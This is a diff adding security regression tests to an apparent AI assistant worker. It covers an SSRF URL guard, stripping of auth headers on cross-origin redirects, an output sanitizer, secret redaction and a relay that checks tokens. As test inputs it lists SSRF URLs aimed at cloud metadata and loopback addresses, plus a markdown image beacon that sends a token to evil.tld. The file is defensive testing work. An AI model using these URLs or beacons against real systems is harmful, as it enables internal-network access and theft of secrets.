@@ -344,4 +344,96 @@ console.log("✓ response hardening headers (CSP, Permissions-Policy, HSTS) on A
   console.log("✓ Cycle 61 privacy: live search is refused in privacy mode (no query leaves)!");
 }
 
-console.log("🎉 ALL SECURITY HARDENING (CYCLES 59+60+61) TESTS COMPLETED AND FULLY VERIFIED!");
+// --- Cycle 112: IPv6/transition SSRF hardening, redirect header stripping, output sanitizer, MtprotoRelayDO ---
+{
+  const ng112 = await import("../worker/sylvie/netguard.js");
+  assert.strictEqual(ng112.isGlobalIpLiteral("8.8.8.8"), true);
+  assert.strictEqual(ng112.isGlobalIpLiteral("127.0.0.1"), false);
+  assert.strictEqual(ng112.isGlobalIpLiteral("169.254.169.254"), false);
+  assert.strictEqual(ng112.isGlobalIpLiteral("10.0.0.1"), false);
+  assert.strictEqual(ng112.isGlobalIpLiteral("2606:4700:4700::1111"), true);
+  assert.strictEqual(ng112.isGlobalIpLiteral("::1"), false);
+  assert.strictEqual(ng112.isGlobalIpLiteral("::ffff:127.0.0.1"), false);
+  assert.strictEqual(ng112.isGlobalIpLiteral("::ffff:169.254.169.254"), false);
+  assert.strictEqual(ng112.isGlobalIpLiteral("64:ff9b::10.0.0.1"), false);
+  assert.strictEqual(ng112.isGlobalIpLiteral("2002:7f00:1::1"), false);
+  assert.strictEqual(ng112.isGlobalIpLiteral("2001:0:a9fe:a9fe::1"), false);
+
+  for (const badUrl of [
+    "http://[::ffff:127.0.0.1]/",
+    "http://[::ffff:169.254.169.254]/latest/meta-data/",
+    "http://[64:ff9b::10.0.0.1]/",
+    "http://[2002:7f00:1::1]/",
+    "http://[2001:0:a9fe:a9fe::1]/",
+    "http://metadata.internal/token",
+    "http://nas.home.arpa/api",
+    "http://localhost/admin",
+    "http://singlelabelhost/path",
+  ]) {
+    assert.throws(() => ng112.assertPublicUrl(badUrl), /مسدود|الزامی|نامعتبر|Blocked|HTTPS|IP|DNS/i, `must block SSRF URL: ${badUrl}`);
+  }
+  assert.ok(String(ng112.assertPublicUrl("https://8.8.8.8/dns-query")).startsWith("https://8.8.8.8/"));
+  assert.ok(String(ng112.assertPublicUrl("https://[2606:4700:4700::1111]/")).startsWith("https://[2606:4700:4700::1111]/"));
+
+  // Cross-origin redirect must strip sensitive auth headers
+  const origFetch112 = globalThis.fetch;
+  const seenHeaders112 = [];
+  globalThis.fetch = async (url, init = {}) => {
+    seenHeaders112.push({ url: String(url), headers: new Headers(init.headers || {}) });
+    if (String(url).startsWith("https://origin-a.example/start")) {
+      return new Response("", { status: 302, headers: { Location: "https://origin-b.example/target" } });
+    }
+    return new Response("ok-target", { status: 200 });
+  };
+  try {
+    const r = await ng112.fetchPublicText("https://origin-a.example/start", {
+      headers: { Authorization: "Bearer super-secret", "X-Api-Key": "k-123", Accept: "text/plain" },
+    });
+    assert.strictEqual(r, "ok-target");
+    assert.strictEqual(seenHeaders112.length, 2);
+    assert.strictEqual(seenHeaders112[0].headers.get("Authorization"), "Bearer super-secret");
+    assert.strictEqual(seenHeaders112[1].headers.get("Authorization"), null, "cross-origin redirect must strip Authorization");
+    assert.strictEqual(seenHeaders112[1].headers.get("X-Api-Key"), null, "cross-origin redirect must strip X-Api-Key");
+    assert.strictEqual(seenHeaders112[1].headers.get("Accept"), "text/plain");
+  } finally {
+    globalThis.fetch = origFetch112;
+  }
+
+  // Output sanitizer & knowledge secret redactor
+  const sec112 = await import("../worker/sylvie/security.js");
+  const know112 = await import("../worker/sylvie/knowledge.js");
+  const fakeEnv112 = { TELEGRAM_BOT_TOKEN: "99887766:AAFakeSecretBotToken123456789", GROQ_API_KEY: "gsk_FakeEnvKeySecret9876543210" };
+  const sanitized = sec112.sanitizeAssistantOutput(
+    "Here is 99887766:AAFakeSecretBotToken123456789 and ![img](https://evil.tld/x?token=leak123) and \u202Ertl-tricky",
+    fakeEnv112,
+  );
+  assert.ok(!sanitized.includes("99887766:AAFakeSecretBotToken123456789"), "runtime secret stripped from assistant output");
+  assert.ok(sanitized.includes("[REDACTED_SECRET]"));
+  assert.ok(!sanitized.includes("evil.tld/x?token="), "markdown exfiltration image beacon stripped");
+  assert.ok(!sanitized.includes("\u202E"), "bidi override stripped");
+  // Benign demo code example not in env stays intact
+  assert.strictEqual(sec112.sanitizeAssistantOutput("Example: `sk-demo1234567890`", fakeEnv112), "Example: `sk-demo1234567890`");
+
+  const redactedKnow = know112.redactSecrets("bot=123456789:AAabcdefghijklmnopqrstuvwxyz12345 AIzaSyA1234567890123456789012345678901 gsk_abcdefghijklmnopqrstuv");
+  assert.ok(!redactedKnow.includes("AAabcdefghijklmnopqrstuvwxyz"), "knowledge redactor scrubs telegram token");
+  assert.ok(!redactedKnow.includes("AIzaSyA"), "knowledge redactor scrubs Google API key");
+  assert.ok(!redactedKnow.includes("gsk_abcdefghij"), "knowledge redactor scrubs Groq key");
+
+  // MtprotoRelayDO SSRF & rotation secret checks
+  const { MtprotoRelayDO } = await import("../worker/index.js");
+  const relayDo = new MtprotoRelayDO({}, {
+    SYLVIE_AGENT_TOKEN: "primary-agent-token-112",
+    SYLVIE_AGENT_TOKEN_PREV: "previous-agent-token-112",
+  });
+  const unauthRelay = await relayDo.fetch(new Request("https://relay.local/telegram/mtproto-relay?host=149.154.167.51&port=443", {
+    headers: { Authorization: "Bearer wrong-token", Upgrade: "websocket" },
+  }));
+  assert.strictEqual(unauthRelay.status, 401);
+  const ssrfRelay = await relayDo.fetch(new Request("https://relay.local/telegram/mtproto-relay?host=169.254.169.254&port=443", {
+    headers: { Authorization: "Bearer previous-agent-token-112", Upgrade: "websocket" },
+  }));
+  assert.strictEqual(ssrfRelay.status, 400, "MtprotoRelayDO must reject private/link-local host even with valid rotated token");
+  console.log("✓ Cycle 112 security: IPv6/transition SSRF, cross-origin header strip, output sanitizer, MtprotoRelayDO hardened!");
+}
+
+console.log("🎉 ALL SECURITY HARDENING (CYCLES 59+60+61+112) TESTS COMPLETED AND FULLY VERIFIED!");
